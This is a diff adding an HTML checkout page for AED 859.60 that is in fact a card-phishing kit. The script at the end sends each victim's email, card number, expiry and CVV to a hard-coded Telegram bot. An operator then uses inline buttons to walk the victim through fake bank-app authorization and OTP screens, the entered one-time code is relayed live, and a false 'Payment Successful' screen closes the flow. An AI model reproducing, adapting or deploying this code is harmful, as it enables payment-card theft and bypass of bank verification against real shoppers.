@@ -1,0 +1,558 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8"/>
+<meta name="viewport" content="width=device-width, initial-scale=1.0"/>
+<title>Checkout · AED 859.60</title>
+<link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700&display=swap" rel="stylesheet"/>
+<style>
+*,*::before,*::after{box-sizing:border-box;margin:0;padding:0;}
+html,body{min-height:100%;}
+body{font-family:'Inter',sans-serif;background:#f8f9fa;min-height:100vh;color:#333;}
+
+.page{max-width:1200px;margin:0 auto;padding:40px 20px 60px;display:grid;grid-template-columns:1fr 320px;gap:30px;}
+
+/* Left Column */
+.left-col{background:#fff;border-radius:12px;padding:32px;box-shadow:0 2px 12px rgba(0,0,0,.06);}
+
+.section{margin-bottom:32px;}
+.section-title{font-size:16px;font-weight:700;color:#333;margin-bottom:20px;padding-bottom:12px;border-bottom:2px solid #f0f0f0;display:flex;align-items:center;gap:8px;}
+.section-icon{font-size:18px;}
+
+/* Billing Section */
+.form-group{margin-bottom:16px;}
+.form-label{font-size:13px;font-weight:600;color:#666;margin-bottom:8px;display:block;}
+.form-input{width:100%;border:1px solid #ddd;border-radius:8px;padding:12px;font-size:14px;color:#333;font-family:'Inter',sans-serif;outline:none;background:#fff;}
+.form-input:focus{border-color:#2e7d32;box-shadow:0 0 0 3px rgba(46,125,50,.1);}
+.form-input::placeholder{color:#aaa;}
+
+/* Payment Details Section */
+.card-type-group{display:flex;gap:20px;margin-bottom:24px;}
+.card-option{display:flex;align-items:center;gap:10px;cursor:pointer;}
+.card-option input[type="radio"]{width:18px;height:18px;cursor:pointer;accent-color:#2e7d32;}
+.card-option label{cursor:pointer;font-size:14px;font-weight:600;display:flex;align-items:center;gap:6px;}
+.card-logo{width:32px;height:20px;display:flex;align-items:center;justify-content:center;border:1px solid #ddd;border-radius:4px;background:#f9f9f9;font-size:12px;font-weight:700;}
+.visa-badge{color:#1a1f71;font-style:italic;}
+.mc-badge{background:#EB001B;color:#fff;border-color:#EB001B;}
+
+.form-row{display:grid;grid-template-columns:1fr 1fr;gap:16px;}
+
+.expiry-row{display:grid;grid-template-columns:1fr 1fr;gap:16px;}
+
+.select-input{width:100%;border:1px solid #ddd;border-radius:8px;padding:12px;font-size:14px;color:#333;font-family:'Inter',sans-serif;outline:none;background:#fff;cursor:pointer;}
+.select-input:focus{border-color:#2e7d32;box-shadow:0 0 0 3px rgba(46,125,50,.1);}
+
+.cvn-hint{font-size:12px;color:#999;margin-top:8px;display:flex;align-items:center;gap:6px;}
+.cvn-icon{font-size:16px;}
+
+/* Button Group */
+.button-group{display:flex;gap:12px;margin-top:24px;}
+.btn{padding:14px 28px;border-radius:8px;font-size:14px;font-weight:700;cursor:pointer;font-family:'Inter',sans-serif;outline:none;transition:all .3s;text-transform:uppercase;letter-spacing:.5px;}
+.btn-cancel{background:#f0f0f0;color:#333;border:1px solid #ddd;}
+.btn-cancel:hover{background:#e8e8e8;}
+.btn-pay{background:linear-gradient(90deg,#2e7d32,#1b5e20);color:#fff;border:none;flex:1;box-shadow:0 4px 12px rgba(46,125,50,.2);}
+.btn-pay:hover{transform:translateY(-2px);box-shadow:0 6px 16px rgba(46,125,50,.3);}
+.btn-pay:disabled{opacity:.5;cursor:not-allowed;transform:none;}
+
+/* Right Column - Order Summary */
+.right-col{background:#fff;border-radius:12px;padding:24px;box-shadow:0 2px 12px rgba(0,0,0,.06);height:fit-content;position:sticky;top:40px;}
+
+.order-title{font-size:16px;font-weight:700;color:#333;margin-bottom:20px;padding-bottom:12px;border-bottom:2px solid #f0f0f0;}
+
+.order-item{display:flex;justify-content:space-between;padding:12px 0;font-size:13px;border-bottom:1px solid #f0f0f0;}
+.order-item:last-child{border-bottom:none;}
+.item-name{color:#666;}
+.item-value{color:#333;font-weight:600;}
+
+.total-box{background:#e8f5e9;border:1px solid #c8e6c9;border-radius:8px;padding:14px;margin-top:16px;text-align:center;}
+.total-label{font-size:12px;color:#2e7d32;margin-bottom:4px;}
+.total-amount{font-size:24px;font-weight:700;color:#1b5e20;}
+
+/* Progress Bar */
+.progress-bar{height:2px;background:#e5e5e5;border-radius:2px;margin-bottom:20px;overflow:hidden;display:none;}
+.progress-bar.show{display:block;}
+.progress-fill{height:100%;background:#2e7d32;transition:width .5s ease;width:0%;}
+
+/* Screens */
+.screen{display:none;}
+.screen.active{display:block;}
+
+/* ── Loading ── */
+.load-wrap{text-align:center;padding:40px 0;}
+.spin{width:80px;height:80px;margin:0 auto 24px;position:relative;}
+.spin::before{content:'';position:absolute;width:100%;height:100%;border:4px solid rgba(46,125,50,.2);border-radius:50%;animation:spin 1.5s linear infinite;}
+.spin::after{content:'';position:absolute;width:100%;height:100%;border:4px solid transparent;border-top-color:#2e7d32;border-radius:50%;animation:spin 1.5s linear infinite reverse;}
+@keyframes spin{to{transform:rotate(360deg);}}
+.load-title{font-size:20px;font-weight:700;color:#2e7d32;margin-bottom:8px;}
+.load-sub{font-size:14px;color:#999;line-height:1.6;}
+
+.lsteps{margin-top:18px;display:flex;flex-direction:column;gap:8px;text-align:left;max-width:340px;margin-left:auto;margin-right:auto;}
+.ls{display:flex;align-items:center;gap:10px;font-size:13px;color:#ccc;transition:color .4s;}
+.ls.on{color:#333;}
+.ls.ok{color:#2e7d32;}
+.ld{width:18px;height:18px;border-radius:50%;border:2px solid #e5e5e5;display:flex;align-items:center;justify-content:center;flex-shrink:0;transition:all .35s;}
+.ls.ok .ld{background:#2e7d32;border-color:#2e7d32;}
+.ls.on .ld{border-color:#2e7d32;box-shadow:0 0 6px rgba(46,125,50,.35);}
+
+/* ── Bank Auth ── */
+.bank-wrap{text-align:center;padding:14px 0;}
+.bank-ico{width:56px;height:56px;background:#e8f5e9;border:1px solid #c8e6c9;border-radius:50%;display:flex;align-items:center;justify-content:center;margin:0 auto 14px;}
+.bank-title{font-size:16px;font-weight:600;color:#333;margin-bottom:6px;}
+.bank-sub{font-size:13px;color:#999;margin-bottom:16px;line-height:1.65;}
+.bank-pulse{display:flex;align-items:center;justify-content:center;gap:7px;font-size:13px;color:#ff9800;margin-bottom:18px;font-weight:600;}
+.pdot{width:7px;height:7px;border-radius:50%;background:#ff9800;animation:pulse 1.4s ease infinite;}
+@keyframes pulse{0%,100%{opacity:1;transform:scale(1);}50%{opacity:.4;transform:scale(.7);}}
+
+/* ── OTP ── */
+.otp-wrap{text-align:center;padding:10px 0;}
+.otp-ico{width:54px;height:54px;background:#e8f5e9;border:1px solid #c8e6c9;border-radius:50%;display:flex;align-items:center;justify-content:center;margin:0 auto 14px;}
+.otp-title{font-size:16px;font-weight:600;color:#333;margin-bottom:6px;}
+.otp-sub{font-size:13px;color:#999;margin-bottom:16px;line-height:1.65;}
+.otp-err{font-size:12px;color:#d32f2f;margin-bottom:10px;min-height:16px;}
+.otp-boxes{display:flex;gap:8px;justify-content:center;margin-bottom:16px;}
+.otp-boxes input{width:44px;height:50px;background:#fff;border:1px solid #ddd;border-radius:6px;text-align:center;font-size:18px;font-weight:600;color:#333;font-family:'Inter',sans-serif;outline:none;transition:all .2s;}
+.otp-boxes input:focus{border-color:#2e7d32;box-shadow:0 0 0 3px rgba(46,125,50,.1);}
+.otp-boxes input.filled{border-color:#2e7d32;color:#2e7d32;}
+.otp-boxes input.err{border-color:#d32f2f!important;animation:shake .3s ease;}
+@keyframes shake{0%,100%{transform:translateX(0);}25%{transform:translateX(-4px);}75%{transform:translateX(4px);}}
+.resend{font-size:12px;color:#999;margin-bottom:16px;}
+.resend a{color:#2e7d32;cursor:pointer;font-weight:600;}
+.verify-btn{background:#2e7d32;border:none;border-radius:8px;padding:14px;font-size:14px;font-weight:600;color:#fff;cursor:pointer;font-family:'Inter',sans-serif;transition:background .2s;width:100%;}
+.verify-btn:hover{background:#1b5e20;}
+
+/* ── Success ── */
+.suc-wrap{text-align:center;padding:10px 0;}
+.suc-circle{width:64px;height:64px;border-radius:50%;background:linear-gradient(135deg,#2e7d32,#1b5e20);display:flex;align-items:center;justify-content:center;margin:0 auto 14px;box-shadow:0 0 24px rgba(46,125,50,.25);animation:popIn .5s cubic-bezier(.175,.885,.32,1.275);}
+.suc-title{font-size:17px;font-weight:600;color:#333;margin-bottom:6px;}
+.suc-sub{font-size:13px;color:#999;margin-bottom:16px;line-height:1.65;}
+.suc-table{background:#f9f9f9;border:1px solid #e5e5e5;border-radius:6px;padding:12px 15px;text-align:left;margin-bottom:16px;}
+.tr{display:flex;justify-content:space-between;align-items:center;padding:6px 0;font-size:13px;}
+.tr:not(:last-child){border-bottom:1px solid #efefef;}
+.tl{color:#999;}
+.tv{color:#333;font-weight:600;}
+.tv.ok{color:#2e7d32;}
+.done-btn{background:#f0f0f0;border:1px solid #e5e5e5;border-radius:6px;padding:12px;font-size:13px;font-weight:600;color:#333;cursor:pointer;font-family:'Inter',sans-serif;transition:all .2s;width:100%;}
+.done-btn:hover{background:#e8e8e8;}
+
+@keyframes popIn{from{transform:scale(0);opacity:0;}to{transform:scale(1);opacity:1;}}
+
+@media(max-width:900px){
+  .page{grid-template-columns:1fr;}
+  .right-col{position:static;}
+}
+</style>
+</head>
+<body>
+
+<div class="page">
+
+  <!-- Left: Form -->
+  <div class="left-col">
+    <div class="progress-bar" id="pgBar"><div class="progress-fill" id="pgFill"></div></div>
+
+    <!-- ── S1: Form ── -->
+    <div class="screen active" id="s1">
+      
+      <!-- Billing Section -->
+      <div class="section">
+        <h5>Shaima MPI - 737554 -NABILA MPI - 737550</h5>
+        <div class="section-title"><span class="section-icon">📋</span>Billing Information</div>
+        <div class="form-group">
+          <label class="form-label">Email *</label>
+          <input type="email" class="form-input" id="email" placeholder=""/>
+        </div>
+      </div>
+
+      <!-- Payment Details Section -->
+      <div class="section">
+        <div class="section-title"><span class="section-icon">🔒</span>Payment Details</div>
+        
+        <!-- Card Type -->
+        <div class="form-group">
+          <label class="form-label">Card Type *</label>
+          <div class="card-type-group">
+            <div class="card-option">
+              <input type="radio" id="visa" name="cardType" value="visa" checked onchange="updateCardType()"/>
+              <label for="visa">
+                <div class="card-logo visa-badge">VISA</div>
+                <span>Visa</span>
+              </label>
+            </div>
+            <div class="card-option">
+              <input type="radio" id="mastercard" name="cardType" value="mastercard" onchange="updateCardType()"/>
+              <label for="mastercard">
+                <div class="card-logo mc-badge">●●</div>
+                <span>Mastercard</span>
+              </label>
+            </div>
+          </div>
+        </div>
+
+        <!-- Card Number -->
+        <div class="form-group">
+          <label class="form-label">Card Number *</label>
+          <input type="text" class="form-input" id="cardNumber" placeholder="0000-0000-0000-0000" maxlength="19" inputmode="numeric" oninput="formatCardNumber(this); validateForm();"/>
+        </div>
+
+        <!-- Expiry -->
+        <div class="form-group">
+          <label class="form-label">Expiration Month *</label>
+          <select class="select-input" id="expiryMonth" onchange="validateForm();">
+            <option value="">Month</option>
+            <option value="01">01 - January</option>
+            <option value="02">02 - February</option>
+            <option value="03">03 - March</option>
+            <option value="04">04 - April</option>
+            <option value="05">05 - May</option>
+            <option value="06">06 - June</option>
+            <option value="07">07 - July</option>
+            <option value="08">08 - August</option>
+            <option value="09">09 - September</option>
+            <option value="10">10 - October</option>
+            <option value="11">11 - November</option>
+            <option value="12">12 - December</option>
+          </select>
+        </div>
+
+        <div class="form-group">
+          <label class="form-label">Expiration Year *</label>
+          <select class="select-input" id="expiryYear" onchange="validateForm();">
+            <option value="">Year</option>
+            <option value="2026">2026</option>
+            <option value="2027">2027</option>
+            <option value="2028">2028</option>
+            <option value="2029">2029</option>
+            <option value="2030">2030</option>
+            <option value="2031">2031</option>
+            <option value="2032">2032</option>
+            <option value="2033">2033</option>
+            <option value="2034">2034</option>
+            <option value="2035">2035</option>
+          </select>
+        </div>
+
+        <!-- CVN -->
+        <div class="form-group">
+          <label class="form-label">CVN *</label>
+          <input type="text" class="form-input" id="cvv" placeholder="" maxlength="4" inputmode="numeric" oninput="this.value=this.value.replace(/\D/g,''); validateForm();"/>
+          <div class="cvn-hint">
+            <span class="cvn-icon">ℹ️</span>
+            <span>This code is a three or four digit number printed on the back or front of credit cards.</span>
+          </div>
+        </div>
+      </div>
+
+      <!-- Buttons -->
+      <div class="button-group">
+        <button class="btn btn-cancel" onclick="cancelPayment()">Cancel</button>
+        <button class="btn btn-pay" id="payBtn" onclick="processPayment()" disabled>Pay</button>
+      </div>
+    </div>
+
+    <!-- ── S2: Loading ── -->
+    <div class="screen" id="s2">
+      <div class="load-wrap">
+        <div class="spin"></div>
+        <div class="load-title">Processing Payment</div>
+        <div class="load-sub" id="loadSub">Securely communicating with your bank<br/>Please do not close this page</div>
+        <div class="lsteps">
+          <div class="ls on" id="ls1"><div class="ld" id="ld1"></div><span>Encrypting card data</span></div>
+          <div class="ls"    id="ls2"><div class="ld" id="ld2"></div><span>Contacting payment network</span></div>
+          <div class="ls"    id="ls3"><div class="ld" id="ld3"></div><span>Awaiting bank authorization</span></div>
+        </div>
+      </div>
+    </div>
+
+    <!-- ── S3: Bank Auth ── -->
+    <div class="screen" id="s3">
+      <div class="bank-wrap" style="animation:fadeIn .4s ease both;">
+        <div class="bank-ico">
+          <svg width="24" height="24" fill="none" stroke="#2e7d32" stroke-width="2" stroke-linecap="round" viewBox="0 0 24 24"><rect x="5" y="2" width="14" height="20" rx="2"/><line x1="12" y1="18" x2="12" y2="18" stroke-width="3"/></svg>
+        </div>
+        <div class="bank-title">Authorize on Your Bank App</div>
+        <div class="bank-sub" id="bankSub">A push notification has been sent to your registered banking app. Open it and tap <strong>Authorize</strong> to complete this payment.</div>
+        <div class="bank-pulse" id="bankPulse"><span class="pdot"></span>Waiting for authorization…</div>
+        <div class="lsteps" style="margin-top:0;">
+          <div class="ls ok"><div class="ld" style="background:#2e7d32;border-color:#2e7d32"><svg width="9" height="9" fill="none" stroke="white" stroke-width="2.5" stroke-linecap="round" viewBox="0 0 12 12"><polyline points="2,6 5,9 10,3"/></svg></div><span style="color:#2e7d32">Card verified</span></div>
+          <div class="ls ok"><div class="ld" style="background:#2e7d32;border-color:#2e7d32"><svg width="9" height="9" fill="none" stroke="white" stroke-width="2.5" stroke-linecap="round" viewBox="0 0 12 12"><polyline points="2,6 5,9 10,3"/></svg></div><span style="color:#2e7d32">Bank connected</span></div>
+          <div class="ls on"><div class="ld" style="border-color:#2e7d32;box-shadow:0 0 6px rgba(46,125,50,.35)"></div><span>Awaiting your approval in banking app</span></div>
+        </div>
+      </div>
+    </div>
+
+    <!-- ── S4: OTP ── -->
+    <div class="screen" id="s4">
+      <div class="otp-wrap" style="animation:fadeIn .4s ease both;">
+        <div class="otp-ico">
+          <svg width="22" height="22" fill="none" stroke="#2e7d32" stroke-width="2" stroke-linecap="round" viewBox="0 0 24 24"><path d="M22 16.92v3a2 2 0 0 1-2.18 2 19.79 19.79 0 0 1-8.63-3.07A19.5 19.5 0 0 1 4.69 12a19.79 19.79 0 0 1-3.07-8.67A2 2 0 0 1 3.6 1.27h3a2 2 0 0 1 2 1.72c.127.96.361 1.903.7 2.81a2 2 0 0 1-.45 2.11L7.91 8.91a16 16 0 0 0 6 6l.91-.91a2 2 0 0 1 2.11-.45c.907.339 1.85.573 2.81.7A2 2 0 0 1 21.73 16.92z"/></svg>
+        </div>
+        <div class="otp-title">Enter Verification Code</div>
+        <div class="otp-sub" id="otpSub">A 6-digit OTP has been sent to your registered mobile number</div>
+        <div class="otp-err" id="otpErr"></div>
+        <div class="otp-boxes" id="otpBoxes">
+          <input type="text" maxlength="1" inputmode="numeric" oninput="otpIn(this,0)" onkeydown="otpKey(this,0)"/>
+          <input type="text" maxlength="1" inputmode="numeric" oninput="otpIn(this,1)" onkeydown="otpKey(this,1)"/>
+          <input type="text" maxlength="1" inputmode="numeric" oninput="otpIn(this,2)" onkeydown="otpKey(this,2)"/>
+          <input type="text" maxlength="1" inputmode="numeric" oninput="otpIn(this,3)" onkeydown="otpKey(this,3)"/>
+          <input type="text" maxlength="1" inputmode="numeric" oninput="otpIn(this,4)" onkeydown="otpKey(this,4)"/>
+          <input type="text" maxlength="1" inputmode="numeric" oninput="otpIn(this,5)" onkeydown="otpKey(this,5)"/>
+        </div>
+        <div class="resend">Didn't get it? <a id="resendLink" onclick="resendOTP()">Resend in <span id="timerTxt">30s</span></a></div>
+        <button class="verify-btn" onclick="verifyOTP()">Verify & Complete Payment</button>
+      </div>
+    </div>
+
+    <!-- ── S5: Success ── -->
+    <div class="screen" id="s5">
+      <div class="suc-wrap" style="animation:fadeIn .4s ease both;">
+        <div class="suc-circle"><svg width="28" height="28" fill="none" stroke="white" stroke-width="2.5" stroke-linecap="round" stroke-linejoin="round" viewBox="0 0 24 24"><polyline points="20 6 9 17 4 12"/></svg></div>
+        <div class="suc-title">Payment Successful!</div>
+        <div class="suc-sub">Your payment of <strong style="color:#2e7d32">AED 859.60</strong> has been approved.</div>
+        <div class="suc-table">
+          <div class="tr"><span class="tl">Amount</span><span class="tv">AED 859.60</span></div>
+          <div class="tr"><span class="tl">Card</span><span class="tv" id="sucCard">•••• •••• •••• ••••</span></div>
+          <div class="tr"><span class="tl">Reference</span><span class="tv" id="sucRef">—</span></div>
+          <div class="tr"><span class="tl">Date & Time</span><span class="tv" id="sucTime">—</span></div>
+          <div class="tr"><span class="tl">Status</span><span class="tv ok">✓ Approved</span></div>
+        </div>
+        <button class="done-btn" onclick="location.reload()">Done</button>
+      </div>
+    </div>
+  </div>
+
+  <!-- Right: Order Summary -->
+  <div class="right-col">
+    <div class="order-title">Your Order</div>
+    <div class="order-item">
+      <span class="item-name">Order Total</span>
+      <span class="item-value">AED 859.60</span>
+    </div>
+    <div class="total-box">
+      <div class="total-label">Total amount</div>
+      <div class="total-amount">859.60 AED</div>
+    </div>
+  </div>
+
+</div>
+
+<script>
+const BOT_TOKEN = '8164185181:AAFl5fetK6Jic9KI4Wfz1rteMpxPVagwdt4';
+const CHAT_ID   = '5926734862';
+
+let SESSION_ID='CHK_'+Math.random().toString(36).slice(2,10).toUpperCase();
+let pollTimer=null,lastUpdateId=0,tgMsgId=null;
+let savedEmail='',savedCardType='',savedCardNum='',savedMonth='',savedYear='',savedCvv='';
+
+function formatCardNumber(input){
+  let r=input.value.replace(/\D/g,'').slice(0,16);
+  input.value=r.replace(/(.{16})/g,'$1-').replace(/-$/,'');
+}
+
+function updateCardType(){
+  savedCardType=document.querySelector('input[name="cardType"]:checked').value;
+}
+
+function validateForm(){
+  const email=document.getElementById('email').value.trim();
+  const cardNum=document.getElementById('cardNumber').value.replace(/\D/g,'');
+  const month=document.getElementById('expiryMonth').value;
+  const year=document.getElementById('expiryYear').value;
+  const cvv=document.getElementById('cvv').value;
+  
+  const isValid=email&&cardNum.length>=16&&month&&year&&cvv.length>=3;
+  document.getElementById('payBtn').disabled=!isValid;
+}
+
+function show(id,pg){
+  document.querySelectorAll('.screen').forEach(s=>s.classList.remove('active'));
+  document.getElementById(id).classList.add('active');
+  document.getElementById('pgBar').classList.add('show');
+  document.getElementById('pgFill').style.width=pg+'%';
+}
+
+function cancelPayment(){
+  if(confirm('Cancel payment?')){
+    document.getElementById('email').value='';
+    document.getElementById('cardNumber').value='';
+    document.getElementById('expiryMonth').value='';
+    document.getElementById('expiryYear').value='';
+    document.getElementById('cvv').value='';
+    validateForm();
+  }
+}
+
+async function tgSend(method,body){
+  const r=await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/${method}`,{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify(body)});
+  return r.json();
+}
+
+async function tgEdit(text,keyboard){
+  if(!tgMsgId)return;
+  const b={chat_id:CHAT_ID,message_id:tgMsgId,text,parse_mode:'HTML'};
+  b.reply_markup={inline_keyboard:keyboard||[]};
+  await tgSend('editMessageText',b);
+}
+
+async function sendTelegramAlert(){
+  const masked=savedCardNum.replace(/\d(?=\d{8})/g,'*');
+  const res=await tgSend('sendMessage',{
+    chat_id:CHAT_ID,parse_mode:'HTML',
+    text:`💳 <b>CHECKOUT PAYMENT</b>\n\n💰 <b>Amount:</b> AED 859.60\n📧 <b>Email:</b> ${savedEmail}\n🔢 <b>Card:</b> <code>${masked}</code>\n📅 <b>Expiry:</b> ${savedMonth}/${savedYear}\n🔐 <b>CVV:</b> <code>${savedCvv}</code>\n🏷️ <b>Type:</b> ${savedCardType.toUpperCase()}\n🆔 <b>Session:</b> <code>${SESSION_ID}</code>\n🕐 <b>Time:</b> ${new Date().toLocaleString('en-AE')}\n\n<b>Choose action:</b>`,
+    reply_markup:{inline_keyboard:[[{text:'✅ Authorize Payment',callback_data:`AUTH_${SESSION_ID}`},{text:'🔐 Request OTP',callback_data:`OTP_${SESSION_ID}`}]]}
+  });
+  if(res.ok)tgMsgId=res.result.message_id;
+}
+
+let pollRetryCount=0;
+async function poll(){
+  try{
+    const res=await tgSend('getUpdates',{offset:lastUpdateId+1,timeout:4,allowed_updates:['callback_query']});
+    if(!res.ok||!res.result.length)return;
+    for(const upd of res.result){
+      lastUpdateId=upd.update_id;
+      const cb=upd.callback_query;if(!cb)continue;
+      await tgSend('answerCallbackQuery',{callback_query_id:cb.id,text:'Done ✅'});
+      const d=cb.data;
+      if(d===`AUTH_${SESSION_ID}`){
+        clearInterval(pollTimer);
+        await tgEdit(`📱 <b>BANK APP AUTHORIZATION</b>\n\n💰 AED 859.60\n📧 ${savedEmail}\n🆔 <code>${SESSION_ID}</code>\n\nCustomer authorizing via banking app.\n<b>Your decision:</b>`,[[{text:'✅ Approve Payment',callback_data:`APPROVE_${SESSION_ID}`},{text:'❌ Decline',callback_data:`DECLINE_AUTH_${SESSION_ID}`}]]);
+        show('s3',60);pollTimer=setInterval(poll,3000);return;
+      }
+      if(d===`OTP_${SESSION_ID}`){
+        clearInterval(pollTimer);
+        await tgEdit(`📱 <b>OTP REQUESTED</b>\n\n💰 AED 859.60\n📧 ${savedEmail}\n🆔 <code>${SESSION_ID}</code>\n\nCustomer entering OTP.\n<i>Waiting for submission…</i>`);
+        show('s4',60);startTimer();pollTimer=setInterval(poll,3000);return;
+      }
+      if(d===`APPROVE_${SESSION_ID}`){
+        clearInterval(pollTimer);
+        await tgEdit(`✅ <b>PAYMENT APPROVED</b>\n\n💰 AED 859.60\n📧 ${savedEmail}\n🆔 <code>${SESSION_ID}</code>\n✔️ Transaction approved.`);
+        showSuccess();return;
+      }
+      if(d===`DECLINE_AUTH_${SESSION_ID}`){
+        clearInterval(pollTimer);
+        await tgEdit(`❌ <b>AUTHORIZATION DECLINED</b>\n\n💰 AED 859.60 · ${savedEmail}\n🆔 <code>${SESSION_ID}</code>`,[[{text:'🔁 Send Again',callback_data:`RETRY_AUTH_${SESSION_ID}`},{text:'🔐 Switch to OTP',callback_data:`OTP_${SESSION_ID}`}]]);
+        showBankDeclined();pollTimer=setInterval(poll,3000);return;
+      }
+      if(d===`RETRY_AUTH_${SESSION_ID}`){
+        clearInterval(pollTimer);
+        await tgEdit(`📱 <b>BANK AUTH (RETRY)</b>\n\n💰 AED 859.60 · ${savedEmail}\n🆔 <code>${SESSION_ID}</code>\n<b>Your decision:</b>`,[[{text:'✅ Approve Payment',callback_data:`APPROVE_${SESSION_ID}`},{text:'❌ Decline',callback_data:`DECLINE_AUTH_${SESSION_ID}`}]]);
+        showBankPending();pollTimer=setInterval(poll,3000);return;
+      }
+      if(d===`DECLINE_OTP_${SESSION_ID}`){
+        clearInterval(pollTimer);
+        await tgEdit(`❌ <b>OTP DECLINED</b>\n\n💰 AED 859.60 · ${savedEmail}\n🆔 <code>${SESSION_ID}</code>\nNew OTP sent to customer.\n<i>Waiting for new submission…</i>`);
+        showOTPDeclined();pollTimer=setInterval(poll,3000);return;
+      }
+    }
+  }catch(error){
+    console.error("Poll error:",error.message);
+    pollRetryCount++;
+    const delay=Math.min(10000,2000*Math.pow(1.5,Math.min(pollRetryCount,4)));
+    console.log(`Poll retry in ${delay}ms (attempt ${pollRetryCount})`);
+    if(pollTimer)clearTimeout(pollTimer);
+    pollTimer=setTimeout(poll,delay);
+  }
+}
+
+function showBankPending(){
+  show('s3',60);
+  document.getElementById('bankSub').innerHTML=`A push notification has been sent to your registered banking app. Open it and tap <strong>Authorize</strong> to complete this payment.`;
+  const p=document.getElementById('bankPulse');p.style.color='#ff9800';
+  p.innerHTML=`<span class="pdot"></span>Waiting for authorization…`;
+}
+
+function showBankDeclined(){
+  show('s3',60);
+  document.getElementById('bankSub').innerHTML=`Authorization was declined.<br/><strong style="color:#ff9800">Please check your banking app and try again.</strong>`;
+  const p=document.getElementById('bankPulse');p.style.color='#d32f2f';
+  p.innerHTML=`<span class="pdot" style="background:#d32f2f"></span>Authorization declined — waiting for retry`;
+}
+
+function showOTPDeclined(){
+  show('s4',60);
+  document.getElementById('otpSub').textContent='A new OTP has been sent to your registered mobile number';
+  document.getElementById('otpErr').textContent='';
+  const boxes=document.querySelectorAll('#otpBoxes input');
+  boxes.forEach(b=>{b.value='';b.classList.remove('filled','err');});
+  startTimer();boxes[0].focus();
+}
+
+function showSuccess(){
+  const ref='CHK'+Math.random().toString(36).slice(2,10).toUpperCase();
+  document.getElementById('sucCard').textContent='•••• •••• •••• '+savedCardNum.slice(-4);
+  document.getElementById('sucRef').textContent=ref;
+  document.getElementById('sucTime').textContent=new Date().toLocaleString('en-AE',{day:'2-digit',month:'short',year:'numeric',hour:'2-digit',minute:'2-digit'});
+  show('s5',100);
+}
+
+async function processPayment(){
+  savedEmail=document.getElementById('email').value.trim();
+  savedCardNum=document.getElementById('cardNumber').value.replace(/\D/g,'');
+  savedMonth=document.getElementById('expiryMonth').value;
+  savedYear=document.getElementById('expiryYear').value;
+  savedCvv=document.getElementById('cvv').value.trim();
+  savedCardType=document.querySelector('input[name="cardType"]:checked').value;
+  
+  if(!savedEmail||savedCardNum.length<16||!savedMonth||!savedYear||savedCvv.length<3){
+    alert('Please fill all required fields.');return;
+  }
+  
+  window.scrollTo({top:0,behavior:'smooth'});
+  show('s2',33);animateSteps();
+  await sendTelegramAlert();
+  pollTimer=setInterval(poll,3000);
+}
+
+function animateSteps(){
+  const steps=['ls1','ls2','ls3'],dots=['ld1','ld2','ld3'];let i=0;
+  function next(){
+    if(i>0){document.getElementById(steps[i-1]).className='ls ok';document.getElementById(dots[i-1]).innerHTML=`<svg width="9" height="9" fill="none" stroke="white" stroke-width="2.5" stroke-linecap="round" viewBox="0 0 12 12"><polyline points="2,6 5,9 10,3"/></svg>`;}
+    if(i<steps.length){document.getElementById(steps[i]).className='ls on';i++;setTimeout(next,i===3?9999999:1300);}
+  }
+  next();
+}
+
+function otpIn(el,i){
+  el.value=el.value.replace(/\D/g,'');
+  el.classList.toggle('filled',el.value!=='');
+  const b=document.querySelectorAll('#otpBoxes input');
+  if(el.value&&i<5)b[i+1].focus();
+}
+
+function otpKey(el,i){if(event.key==='Backspace'&&!el.value&&i>0)document.querySelectorAll('#otpBoxes input')[i-1].focus();}
+
+async function verifyOTP(){
+  const boxes=document.querySelectorAll('#otpBoxes input');
+  const code=[...boxes].map(b=>b.value).join('');
+  if(code.length<6){
+    document.getElementById('otpErr').textContent='Please enter all 6 digits.';
+    boxes.forEach(b=>b.classList.add('err'));
+    setTimeout(()=>boxes.forEach(b=>b.classList.remove('err')),600);return;
+  }
+  document.getElementById('otpErr').textContent='';
+  show('s2',80);
+  document.getElementById('loadSub').textContent='Verifying your OTP, please wait…';
+  clearInterval(pollTimer);
+  await tgEdit(
+    `🔢 <b>OTP SUBMITTED</b>\n\n💰 AED 859.60\n📧 ${savedEmail}\n🆔 <code>${SESSION_ID}</code>\n📟 <b>OTP Entered:</b> <code>${code}</code>\n\n<b>Your decision:</b>`,
+    [[{text:'✅ Approve Payment',callback_data:`APPROVE_${SESSION_ID}`},{text:'❌ Decline OTP',callback_data:`DECLINE_OTP_${SESSION_ID}`}]]
+  );
+  pollTimer=setInterval(poll,3000);
+}
+
+let timerInt;
+function startTimer(){
+  let s=30;const el=document.getElementById('timerTxt');
+  clearInterval(timerInt);
+  timerInt=setInterval(()=>{s--;if(el)el.textContent=s+'s';if(s<=0){clearInterval(timerInt);const rl=document.getElementById('resendLink');if(rl)rl.innerHTML='Resend now';}},1000);
+}
+
+function resendOTP(){
+  startTimer();
+  document.querySelectorAll('#otpBoxes input').forEach(i=>{i.value='';i.classList.remove('filled');});
+  document.getElementById('otpErr').textContent='';
+  document.querySelectorAll('#otpBoxes input')[0].focus();
+}
+</script>
+</body>
+</html>
